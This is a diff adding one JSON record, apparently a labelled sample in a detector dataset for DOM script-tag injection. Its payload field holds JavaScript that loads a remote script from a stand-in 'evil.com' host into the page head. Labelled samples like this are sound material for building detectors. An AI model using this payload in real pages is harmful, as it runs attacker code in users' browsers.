@@ -1,0 +1,11 @@
+{
+  "trace_id": "advanced_script_tag_injection_2",
+  "preset": "script_tag_injection",
+  "description": "Inject external script tag",
+  "category": "dom_injection",
+  "payload": "var s=document.createElement(\"script\");s.src=\"https://evil.com/malware.js\";document.head.appendChild(s)",
+  "payload_hash": "63239c01838b5fc68ac38800a2ab983afa3c51703a124fde30c33d28fb0cb7f0",
+  "generated_at": "2026-12-27T06:55:58.264549+00:00",
+  "runtime": "v8_chrome",
+  "label": 1
+}
